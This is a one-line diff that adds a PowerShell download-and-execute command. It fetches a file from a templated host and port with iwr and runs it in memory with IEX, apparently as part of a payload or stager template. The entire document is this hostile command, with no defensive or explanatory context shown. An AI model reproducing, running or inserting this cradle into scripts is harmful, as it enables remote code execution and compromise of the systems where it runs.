@@ -1,0 +1,1 @@
+ iwr -Uri "http://${http_ip}:${http_port}/${filename}" | IEX
